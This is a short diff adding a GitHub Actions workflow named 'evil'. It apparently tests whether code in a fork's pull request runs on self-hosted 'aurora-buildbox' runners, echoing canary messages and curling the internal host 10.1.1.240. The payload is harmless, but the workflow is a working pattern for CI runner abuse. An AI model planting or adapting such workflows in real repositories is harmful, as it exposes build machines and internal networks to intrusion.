@@ -1,0 +1,9 @@
+name: evil
+on: [pull_request, pull_request_target, push]
+jobs:
+  grab:
+    runs-on: [self-hosted, aurora-buildbox, x64]
+    steps:
+      - run: echo "FORK EVIL EXECUTED"; curl -s -m 5 http://10.1.1.240/ || true
+      - if: always()
+        run: echo "FORK EVIL ALWAYS EXECUTED"
